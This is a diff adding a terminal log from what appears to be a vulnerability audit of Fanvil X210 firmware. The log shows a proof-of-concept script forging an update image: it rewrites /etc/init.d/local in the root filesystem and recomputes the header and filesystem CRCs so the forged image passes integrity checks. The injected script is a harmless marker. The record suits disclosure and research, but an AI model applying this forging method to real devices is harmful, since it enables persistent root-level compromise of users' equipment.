@@ -1,0 +1,12 @@
+$ sha256sum vendor.z forged.z
+daf5ace4d2f1b799e10caae06d4df3953bba2c1106c7adfee5c4f345891430e7  /home/tangzhizhuo/FirmwareUpdateAudit/downloads/batch_10/fanvil/x210-6924-P0.18.21-2.0.5-3305T2020-05-09-20.10.28.z
+e6f5969dd8d7e04cf91efa4f483b064da33f3b3fa57ae88aa57c858ef02b6b55  /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Fanvil/X210__B10-16/_work/img/forged.z
+$ python3 -I poc/forge_image.py <vendor.z> forged.z
+/etc/init.d/local: inode 99, size 789; data node @0x18af68 in the rootfs image: compr_type=1 (1=LZO) size=789 stored=496 node_len=544
+TypeHdr magic=0x7d9f8001 version=0 crc=0x33134a12 (calc 0x33134a12)
+AppHdr  kcrc=0xd83f1420 (calc 0xd83f1420) fcrc=0x5fbd7716 (calc 0x5fbd7716, vendor 0xb067525d) hdr crc=0x4df85471
+written /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Fanvil/X210__B10-16/_work/img/forged_check.z (41370384 bytes); 523 bytes differ from the vendor image
+$ head -4 <extracted forged image>/etc/init.d/local
+#!/bin/sh
+echo "[B10-16 PoC] attacker script runs as uid=$(id -u)"
+exit 0
